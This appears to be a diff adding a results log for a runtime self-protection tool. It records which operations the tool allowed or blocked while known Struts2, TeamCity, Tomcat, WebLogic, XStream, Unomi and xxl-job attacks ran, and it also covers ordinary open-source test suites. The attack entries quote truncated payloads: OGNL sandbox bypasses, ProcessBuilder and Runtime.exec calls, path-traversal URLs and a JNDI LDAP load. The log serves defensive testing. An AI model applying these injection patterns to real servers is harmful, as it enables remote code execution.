+      [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
+      decided by: (new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-s...
+
+attacks/struts2-s2-013-java8: 117 of 210 operations, 85 kinds, notices 152 breakages
+  Connect ALLOW 51, Evaluate ALLOW 10, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 47
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
+      decided by: (new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-s...
+
+attacks/struts2-s2-015-java8: 117 of 211 operations, 82 kinds, notices 172 breakages
+  Connect ALLOW 49, Evaluate ALLOW 6, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 13, UseFile ALLOW 47
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [#context['xwork.MethodAccessor.denyMethodExecution']=false,#m=#_memberAccess.getClass().getDeclaredField('allowStaticMethodAccess'),#m.setA...
+      decided by: #context['xwork.MethodAccessor.denyMethodExecution']=false,#m=#_memberAccess.get...
+
+attacks/struts2-s2-016-java8: 109 of 197 operations, 82 kinds, notices 171 breakages
+  Assign ALLOW 1, Connect ALLOW 49, Evaluate ALLOW 6, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 45
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [#context["xwork.MethodAccessor.denyMethodExecution"]=false,#f=#_memberAccess.getClass().getDeclaredField("allowStaticMethodAccess"),#f.setA...
+      decided by: #context["xwork.MethodAccessor.denyMethodExecution"]=false,#f=#_memberAccess.get...
+
+attacks/struts2-s2-032-java8: 109 of 820 operations, 78 kinds, notices 176 breakages
+  Assign ALLOW 1, Connect ALLOW 50, Evaluate ALLOW 7, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 5, UseFile ALLOW 41
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,#res=@org.apache.struts2.ServletActionContext@getResponse(),#res.setCharacterEncodin...
+      decided by: #_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,#res=@org.apache.struts2....
+
+attacks/struts2-s2-045-java8: 124 of 853 operations, 83 kinds, notices 153 breakages
+  Connect ALLOW 56, Evaluate ALLOW 10, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 7, UseFile ALLOW 46
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com...
+      decided by: (#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_m...
+
+attacks/struts2-s2-046-java8: 125 of 854 operations, 84 kinds, notices 168 breakages
+  Connect ALLOW 56, Evaluate ALLOW 10, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 7, UseFile ALLOW 47
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION from outside | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionCon...
+      decided by: (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#d...
+
+attacks/struts2-s2-048-java8: 177 of 1835 operations, 111 kinds, notices 208 breakages
+  Connect ALLOW 66, Evaluate ALLOW 15, Evaluate BLOCK 2, Include ALLOW 2, Load ALLOW 3, Resolve ALLOW 1, Serve ALLOW 13, UseFile ALLOW 75
+  2 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [Gangster %{(#dm=@ognl]
+      decided by: %{(#dm=@ognl
+
+attacks/struts2-s2-052-java8: 132 of 324 operations, 99 kinds, notices 141 breakages
+  Connect ALLOW 58, Create BLOCK 1, Evaluate ALLOW 11, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 54
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
+      [com.sun.xml.internal.ws.encoding.xml.XMLMessage$XmlDataSource]
+      decided by: com.sun.xml.internal.ws.encoding.xml.XMLMessage$XmlDataSource
+
+attacks/struts2-s2-053-java8: 89 of 189 operations, 63 kinds, notices 147 breakages
+  Connect ALLOW 42, Evaluate ALLOW 8, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 1, UseFile ALLOW 36
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionCon...
+      decided by: (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#d...
+
+attacks/struts2-s2-057-java8: 165 of 937 operations, 104 kinds, notices 185 breakages
+  Connect ALLOW 63, Evaluate ALLOW 16, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 3, Resolve ALLOW 1, Serve ALLOW 8, UseFile ALLOW 71
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#ct=#request['struts.valueStack'].context).(#cr=#ct['com.opensymphony.xwork2.ActionContext.c...
+      decided by: (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#ct=#request['struts.valueStack']...
+
+attacks/struts2-s2-059-java8: 124 of 964 operations, 90 kinds, notices 172 breakages
+  Connect ALLOW 60, Evaluate ALLOW 10, Evaluate BLOCK 2, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 6, UseFile ALLOW 42
+  2 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#context=#attr['struts.valueStack'].context).(#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#containe...
+      decided by: (#context=#attr['struts.valueStack'].context).(#container=#context['com.opensymp...
+
+attacks/struts2-s2-061-java8: 124 of 965 operations, 92 kinds, notices 172 breakages
+  Connect ALLOW 60, Evaluate ALLOW 9, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 5, UseFile ALLOW 45
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
+      [(#instancemanager=#application["org.apache.tomcat.InstanceManager"]).(#stack=#attr["com.opensymphony.xwork2.util.ValueStack.ValueStack"]).(...
+      decided by: (#instancemanager=#application["org.apache.tomcat.InstanceManager"]).(#stack=#at...
+
+attacks/struts2-s2-066-java17: 131 of 275 operations, 96 kinds, notices 114 breakages
+  Connect ALLOW 53, Evaluate ALLOW 9, Include ALLOW 1, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 59
+
+attacks/teamcity-2023-42793-java17: 438 of 24492 operations, 272 kinds, notices 247 breakages
+  Connect ALLOW 119, Database ALLOW 2, Evaluate ALLOW 16, Include ALLOW 2, Load ALLOW 12, Query ALLOW 44, Resolve ALLOW 4, Serve ALLOW 15, Serve BLOCK 1, Start ALLOW 4, UseFile ALLOW 219
+  1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
+      [/admin/../installLinks.jspf]
+      decided by: /admin/../installLinks.jspf
+
+attacks/teamcity-2024-27198-java17: 454 of 25120 operations, 281 kinds, notices 240 breakages
+  Connect ALLOW 123, Database ALLOW 2, Evaluate ALLOW 16, Include ALLOW 2, Load ALLOW 12, Query ALLOW 46, Resolve ALLOW 6, Serve ALLOW 15, Serve BLOCK 1, Start ALLOW 4, UseFile ALLOW 227
+  1 x Serve PROGRAM for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.ApplicationHttpRequest
+      [/app/rest/users;.jsp]
+      decided by: /app/rest/users;.jsp
+
+attacks/tomcat-2017-12615-java8: 99 of 333 operations, 68 kinds, notices 183 breakages
+  Connect ALLOW 45, Evaluate ALLOW 3, Include ALLOW 3, Resolve ALLOW 1, Serve ALLOW 3, UseFile ALLOW 43, UseFile BLOCK 1
+  1 x UseFile WRITE for NOT_KNOWN NEAR | BLOCK WRITE_RUNNABLE OUTSIDE | org.apache.catalina.webresources.DirResourceSet
+      [/usr/local/tomcat/webapps/ROOT/ohmyraspN.jsp, .jsp]
+      decided by: .jsp
+
+attacks/tomcat-9.0.116-34486-java8: 111 of 369 operations, 77 kinds, notices 127 breakages
+  Connect ALLOW 51, Create BLOCK 1, Evaluate ALLOW 3, Include ALLOW 3, Load ALLOW 2, Resolve ALLOW 4, Serve ALLOW 1, UseFile ALLOW 46
+  1 x Create  for PEER NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | org.apache.commons.collections.map.LazyMap
+      [java.lang.Runtime]
+      decided by: java.lang.Runtime
+
+attacks/tomcat-9.0.97-24813-java8: 111 of 366 operations, 77 kinds, notices 135 breakages
+  Connect ALLOW 48, Evaluate ALLOW 3, Include ALLOW 3, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 52
+
+attacks/unomi-2020-13942-java8: 236 of 3094 operations, 168 kinds, notices 221 breakages
+  Connect ALLOW 132, Evaluate ALLOW 1, Evaluate BLOCK 1, Query ALLOW 2, Resolve ALLOW 15, Serve ALLOW 2, UseFile ALLOW 83
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE |
+      [tcp://N.18.0.3:N]
+      decided by: N.18.0.3
+  1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | org.mvel2.MVEL
+      [Runtime r = Runtime.getRuntime(); r.exec("touch /tmp/ohmyrasp-unomi-touch-success");]
+      decided by: Runtime r = Runtime.getRuntime(); r.exec("touch /tmp/ohmyrasp-unomi-touch-succes...
+
+attacks/weblogic-12.2.1.3-14883-java8: 407 of 2581 operations, 269 kinds, notices 236 breakages
+  Connect ALLOW 160, Evaluate ALLOW 5, Include ALLOW 1, Resolve ALLOW 10, Serve BLOCK 1, Start ALLOW 3, UseFile ALLOW 227
+  1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | weblogic.servlet.internal.RequestEventsFilter
+      [/console/css/%Ne%Ne%Nfconsole.portal]
+      decided by: /console/css/%Ne%Ne%Nfconsole.portal
+  1 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | org.python.core.PyReflectedFunction
+      [sh, -c, env]
+      decided by: sh
+  2 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.python.core.imp
+      [/u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class]
+      decided by: /u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class
+
+attacks/weblogic-12.2.1.3-21839-java8: 413 of 2589 operations, 272 kinds, notices 231 breakages
+  Connect ALLOW 160, Evaluate ALLOW 5, Include ALLOW 1, Load BLOCK 1, Resolve ALLOW 15, Start ALLOW 3, UseFile ALLOW 228
+  1 x Load  for PEER NEAR | BLOCK LOAD_CODE OUTSIDE | weblogic.jndi.internal.ForeignOpaqueReference
+      [ldap://host.docker.internal:N/test]
+      decided by: ldap://host.docker.internal:N/test
+  1 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | org.python.core.PyReflectedFunction
+      [sh, -c, env]
+      decided by: sh
+  2 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.python.core.imp
+      [/u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class]
+      decided by: /u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class
+
+attacks/weblogic-12.2.1.3-2894-java8: 422 of 2761 operations, 280 kinds, notices 265 breakages
+  Connect ALLOW 163, Evaluate ALLOW 5, Include ALLOW 1, Resolve ALLOW 10, Serve ALLOW 2, Start ALLOW 3, UseFile ALLOW 237, UseFile BLOCK 1
+  1 x Start sh in SCRIPT | ALLOW START_PROGRAM CONTENT | org.python.core.PyReflectedFunction
+      [sh, -c, env]
+      decided by: sh
+  1 x UseFile WRITE for NOT_KNOWN NEAR | BLOCK WRITE_RUNNABLE OUTSIDE | com.oracle.webservices.testclient.ws.util.RSDataHelper
+      [/u01/oracle/user_projects/domains/base_domain/servers/AdminServer/tmp/_WL_internal/com.oracle.webservices.wls.ws-testclient-app-wls/4mcj4y/...
+      decided by: ohmyrasp-wlN.jsp
+  2 x UseFile WRITE in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.python.core.imp
+      [/u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class]
+      decided by: /u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class
+
+attacks/xstream-1.4.15-java8: 27 of 36 operations, 23 kinds, notices 94 breakages
+  Connect ALLOW 3, Create BLOCK 1, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 3, UseFile ALLOW 17
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
+      [javax.naming.ldap.Rdn$RdnEntry]
+      decided by: javax.naming.ldap.Rdn
+
+attacks/xstream-1.4.16-java8: 28 of 38 operations, 24 kinds, notices 98 breakages
+  Connect ALLOW 3, Create BLOCK 1, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 3, UseFile ALLOW 18
+  1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
+      [javax.naming.ldap.Rdn$RdnEntry]
+      decided by: javax.naming.ldap.Rdn
+
+attacks/xxljob-unacc-java8: 30 of 41 operations, 24 kinds, notices 107 breakages
+  Connect ALLOW 3, Load ALLOW 2, Resolve ALLOW 1, Start BLOCK 1, UseFile ALLOW 23
+  1 x Start bash SCRIPT for NOT_KNOWN NEAR | BLOCK RUN_SCRIPT OUTSIDE | com.xxl.job.core.util.ScriptUtil
+      [bash, /var/log/xxl-job/gluesource/1_N.sh, demoJobHandler, 0, 0, touch /tmp/ohmyrasp-xxljob-success]
+      decided by: touch /tmp/ohmyrasp-xxljob-success
+
+ordinary/activemq: 1001 of 64255 operations, 538 kinds, notices 291 breakages
+  Connect ALLOW 141, Connect BLOCK 1, Create BLOCK 8, Include ALLOW 1, Load ALLOW 11, Load BLOCK 2, Resolve ALLOW 34, Serve ALLOW 4, Start ALLOW 5, UseFile ALLOW 794
+  1 x Connect tcp for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
+      [tcp://localhost:N]
+      decided by: p://localhost:N
+  1 x Connect tcp for NOT_KNOWN HERE | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.activemq.transport.tcp.TcpTransport
+      [tcp://localhost:N]
+      decided by: tcp://localhost:N
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.activemq.broker.jmx.ManagementContext
+      [tcp://localhost:N]
+      decided by: localhost
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.activemq.transport.tcp.TcpTransport
+      [tcp://localhost:N]
+      decided by: localhost
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE |
+      [tcp://N.17.0.2:N]
+      decided by: N.17.0.2
+  2 x Create  for NOT_KNOWN FAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
+      [java.lang.ProcessBuilder]
+      decided by: java.lang.ProcessBuilder
+  2 x Create  for NOT_KNOWN FAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.DefaultMapper
+      [java.lang.ProcessBuilder]
+      decided by: java.lang.ProcessBuilder
+  2 x Create  for PEER HERE in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
+      [java.lang.ProcessBuilder]
+      decided by: java.lang.ProcessBuilder
+  2 x Create  for PEER HERE in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.DefaultMapper
+      [java.lang.ProcessBuilder]
+      decided by: java.lang.ProcessBuilder
+  2 x Load  for PEER HERE | BLOCK LOAD_CODE OUTSIDE | org.apache.activemq.broker.jmx.ManagementContext
+      [rmi://localhost:N/jmxrmi]
+      decided by: localhost
+
+ordinary/camel: 758 of 50161 operations, 483 kinds, notices 154 breakages
+  Assign ALLOW 1, Connect ALLOW 172, Database ALLOW 5, Evaluate ALLOW 1, Load ALLOW 4, Query ALLOW 15, Resolve ALLOW 25, Serve ALLOW 12, Start ALLOW 17, UseFile ALLOW 506
+
+ordinary/dolphinscheduler: 443 of 9685 operations, 292 kinds, notices 135 breakages
+  Connect ALLOW 192, Database ALLOW 1, Evaluate ALLOW 4, Load ALLOW 1, Query ALLOW 26, Resolve ALLOW 3, Serve ALLOW 8, Start ALLOW 2, UseFile ALLOW 206
+
+ordinary/dubbo: 318 of 10298 operations, 192 kinds, notices 143 breakages
+  Connect ALLOW 102, Connect BLOCK 2, Evaluate ALLOW 2, Load ALLOW 2, Resolve ALLOW 13, Start ALLOW 4, UseFile ALLOW 193
+  2 x Connect file for PEER HERE | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.dubbo.common.extension.ExtensionLoader
+      [file:/work/src/dubbo-config/dubbo-config-api/target/test-classes/META-INF/services/org.apache.dubbo.remoting.Transporter]
+      decided by: file:/work/src/dubbo-config/dubbo-config-api/target/test-classes/
+
+ordinary/flink: 615 of 31100 operations, 362 kinds, notices 197 breakages
+  Connect ALLOW 70, Evaluate ALLOW 2, Load ALLOW 6, Resolve ALLOW 11, Start ALLOW 2, UseFile ALLOW 524
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE |
+      [tcp://N.17.0.4:N]
+      decided by: N.17.0.4
+
+ordinary/geoserver: 1953 of 547252 operations, 1119 kinds, notices 370 breakages
+  Assign ALLOW 5, Connect ALLOW 328, Connect BLOCK 9, Database ALLOW 5, Evaluate ALLOW 5, Include ALLOW 5, Include BLOCK 2, Load ALLOW 6, Query ALLOW 48, Resolve ALLOW 19, Serve ALLOW 16, Start ALLOW 11, UseFile ALLOW 1494
+  2 x Connect file for LET_IN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | it.geosolutions.imageio.stream.input.spi.URLImageInputStreamSpi
+      [file:/work/src/src/restconfig/target/defaultN/watertemp/NCOM_wattemp_N_NTN_12.tiff.ovr]
+      decided by: file:/work/src/src/restconfig/target/defaultN/watertemp/NCOM_wattemp_N_NTN_12.ti...
+  2 x Connect file for LET_IN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.geotools.coverage.util.CoverageUtilities
+      [file:/work/src/src/restconfig/target/defaultN/watertemp/indexer.properties]
+      decided by: file:/work/src/src/restconfig/target/defaultN/watertemp/
+  1 x Connect file for NOT_KNOWN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.vfny.geoserver.util.Requests
+      [file:/work/src/src/main/target/test-classes/org/geoserver/data/test/externalEntities.sld]
+      decided by: file:/work/src/src/main/target/test-classes/org/geoserver/data/test/externalEnti...
+  1 x Connect http for NOT_KNOWN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.batik.util.ParsedURLData
+      [http://localhost:N/styles/burg02.svg]
+      decided by: http://localhost:N/styles/burg02.svg
+  1 x Connect tcp for NOT_KNOWN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.batik.util.ParsedURLData
+      [tcp://localhost:N]
+      decided by: p://localhost:N
+  2 x Connect tcp for NOT_KNOWN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
+      [tcp://localhost:N]
+      decided by: p://localhost:N
+  2 x Include  for NOT_KNOWN NEAR in DOCUMENT | BLOCK READ_ELSEWHERE OUTSIDE | org.geotools.xsd.Parser
+      [file:/this/file/does/not/exist?.XSD]
+      decided by: /this/file/does/not/exist?.XSD
+
+ordinary/hadoop-common: 937 of 39437 operations, 542 kinds, notices 207 breakages
+  Assign ALLOW 1, Connect ALLOW 231, Evaluate ALLOW 2, Load ALLOW 5, Resolve ALLOW 35, Serve ALLOW 2, Start ALLOW 42, UseFile ALLOW 619
+  2 x Connect http for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.hadoop.security.authentication.client.AuthenticatedURL
+      [http://localhost:N/foo/bar?op=RENEWDELEGATIONTOKEN&token=IAAGY2xpZW50BmNsaWVudACKAaKrRa_XigGiz1Iz1wECFGqa7tbaCWHdDA4PtrxFedhQVpntCnRva2VuLW...
+      decided by: localhost
+  2 x Connect http for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | test
+      [http://localhost:N/foo/bar]
+      decided by: localhost
+  2 x Connect tcp for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.hadoop.security.authentication.client.KerberosAuthenticator
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | test
+      [tcp://localhost:N]
+      decided by: localhost
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.hadoop.security.UserGroupInformation
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | test
+      [tcp://localhost:N]
+      decided by: localhost
+
+ordinary/halo: 773 of 28697 operations, 515 kinds, notices 181 breakages
+  Connect ALLOW 229, Evaluate ALLOW 11, Load ALLOW 6, Query ALLOW 2, Resolve ALLOW 9, Start ALLOW 3, UseFile ALLOW 513
+  2 x UseFile DELETE | ALLOW WRITE_ELSEWHERE CONTENT | org.mockito.internal.util.reflection.InstrumentationMemberAccessor
+      [/tmp/junit-N/pat_id_rsaN.tmp]
+      decided by: /tmp/junit-N/pat_id_rsaN.tmp
+  2 x UseFile WRITE | ALLOW WRITE_ELSEWHERE CONTENT | org.mockito.internal.util.reflection.InstrumentationMemberAccessor
+      [/tmp/junit-N/pat_id_rsaN.tmp]
+      decided by: /tmp/junit-N/pat_id_rsaN.tmp
+
+ordinary/hibernate-orm: 2189 of 43466 operations, 1203 kinds, notices 118 breakages
+  Connect ALLOW 224, Database ALLOW 2, Evaluate ALLOW 2, Load ALLOW 5, Query ALLOW 6, Start ALLOW 6, UseFile ALLOW 1944
+
+ordinary/kafka: 749 of 263406 operations, 381 kinds, notices 340 breakages
+  Assign ALLOW 4, Connect ALLOW 294, Connect BLOCK 2, Evaluate ALLOW 2, Evaluate BLOCK 3, Load ALLOW 8, Resolve ALLOW 16, Serve ALLOW 5, Start ALLOW 14, UseFile ALLOW 401
+  2 x Connect tcp for NOT_KNOWN NEAR | BLOCK CONNECT_INSIDE OUTSIDE | org.apache.kafka.common.network.Selector
+      [tcp://localhost:N]
+      decided by: localhost:N
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.http.conn.socket.PlainConnectionSocketFactory
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.http.conn.ssl.SSLConnectionSocketFactory
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.kafka.common.network.Selector
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.kafka.server.IntegrationTestUtils
+      [tcp://localhost:N]
+      decided by: localhost
+  4 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.eclipse.jetty.io.ClientConnector
+      [tcp://localhost:N]
+      decided by: p://localhost:N
+  3 x Evaluate EXPRESSION for PEER HERE | BLOCK WRITE_CODE OUTSIDE | com.sun.tools.javac.main.JavaCompiler
+      [/* * Licensed to the Apache Software Foundation (ASF) under one or more * contributor license agreements. See the NOTICE file distributed w...
+      decided by: apply(
+  2 x UseFile DELETE | ALLOW WRITE_ELSEWHERE CONTENT | org.codehaus.groovy.vmplugin.v8.IndyInterface
+      [/work/src/clients/clients-integration-tests/build/reports/testOutput/org.apache.kafka.clients.consumer.PlaintextConsumerTest.testClassicCon...
+      decided by: /work/src/clients/clients-integration-tests/build/reports/testOutput/org.apache....
+
+ordinary/keycloak: 649 of 9257 operations, 424 kinds, notices 57 breakages
+  Connect ALLOW 70, Load ALLOW 1, Query ALLOW 3, Resolve ALLOW 11, Start ALLOW 2, UseFile ALLOW 562
+
+ordinary/nacos: 785 of 22111 operations, 483 kinds, notices 119 breakages
+  Assign ALLOW 2, Connect ALLOW 115, Database ALLOW 5, Evaluate ALLOW 1, Load ALLOW 5, Query ALLOW 6, Resolve ALLOW 16, Serve ALLOW 21, Start ALLOW 4, UseFile ALLOW 610
+
+ordinary/nifi: 592 of 27932 operations, 385 kinds, notices 282 breakages
+  Connect ALLOW 98, Database ALLOW 5, Evaluate ALLOW 4, Load ALLOW 4, Query ALLOW 15, Query BLOCK 5, Resolve ALLOW 27, Serve ALLOW 3, Start ALLOW 17, UseFile ALLOW 414
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | io.netty.util.internal.SocketUtils
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | okhttp3.internal.platform.Platform
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.commons.net.SocketClient
+      [tcp://localhost:N]
+      decided by: localhost
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | test
+      [tcp://localhost:N]
+      decided by: localhost
+  3 x Query SQL for PEER HERE | BLOCK QUERY_GRAMMAR OUTSIDE | org.apache.calcite.avatica.AvaticaConnection
+      [select name, age from FLOWFILE WHERE name <> '']
+      decided by: <>
+  2 x Query SQL for PEER HERE | BLOCK QUERY_GRAMMAR OUTSIDE | org.hsqldb.jdbc.JDBCConnection
+      [insert into TEST_NULL_INT (id, val1, val2) VALUES (0, NULL, 1)]
+      decided by: (i
+
+ordinary/rocketmq: 779 of 36126 operations, 457 kinds, notices 59 breakages
+  Connect ALLOW 241, Load ALLOW 6, Resolve ALLOW 16, Start ALLOW 6, UseFile ALLOW 510
+
+ordinary/spring-framework: 654 of 28331 operations, 393 kinds, notices 115 breakages
+  Connect ALLOW 84, Evaluate ALLOW 2, Load ALLOW 5, Resolve ALLOW 5, Start ALLOW 12, UseFile ALLOW 546
+
+ordinary/zeppelin: 912 of 37267 operations, 506 kinds, notices 441 breakages
+  Connect ALLOW 160, Database ALLOW 12, Evaluate ALLOW 3, Load ALLOW 2, Query ALLOW 6, Resolve ALLOW 24, Serve ALLOW 8, Start ALLOW 27, Start BLOCK 4, UseFile ALLOW 661, UseFile BLOCK 5
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.thrift.transport.TSocket
+      [tcp://N.17.0.3:N]
+      decided by: N.17.0.3
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.zeppelin.interpreter.remote.RemoteInterpreterUtils
+      [tcp://N.17.0.3:N]
+      decided by: N.17.0.3
+  1 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE | shaded.org.apache.zeppelin.org.apache.thrift.transport.TSocket
+      [tcp://N.17.0.3:N]
+      decided by: N.17.0.3
